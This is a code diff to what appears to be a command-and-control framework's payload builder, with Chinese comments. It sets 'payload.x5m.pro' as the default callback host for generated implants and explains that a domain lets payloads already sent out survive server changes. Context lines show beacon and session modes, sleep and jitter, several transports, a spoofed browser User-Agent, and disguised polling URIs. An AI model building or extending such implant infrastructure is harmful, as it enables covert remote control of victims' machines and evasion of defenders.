@@ -55,6 +55,11 @@ class Config:
             "default_sleep": 5,
             "default_jitter": 20,
             "max_sessions": 512,
+            # 构建面板「回连地址」的默认值。用域名而不是 IP：
+            # 服务端换机器、换线路、加 CDN 时只改 DNS，已经发出去的载荷
+            # 不用重新生成。填 IP 的话换一次就得全部重做。
+            # 想用 IP 直接在面板里改，这里只是初始值。
+            "default_payload_host": "payload.x5m.pro",
             "http_uri_poll": "/api/v1/status",
             "http_uri_result": "/api/v1/metrics",
             "http_user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
@@ -124,7 +129,9 @@ class BuildSpec:
         # 否则 `../../.ssh/authorized_keys` 这类 name 会把产物写出 payloads 目录。
         raw_name = kw.get("name") or ""
         self.name = _safe_payload_name(raw_name) or "yj_" + secrets.token_hex(4)
-        self.host = kw.get("host", "127.0.0.1")
+        # 回连地址允许填域名。原先默认 127.0.0.1，一旦前端漏传就生成一个
+        # 只有本机能连的载荷，双击运行看着正常，永远不上线。
+        self.host = (kw.get("host") or "").strip() or "payload.x5m.pro"
         self.port = self._num(kw.get("port", 8443), 8443, 1, 65535)
         self.transport = kw.get("transport", "tcp")      # tcp | http | https | dns
         self.mode = kw.get("mode", "session")            # session | beacon
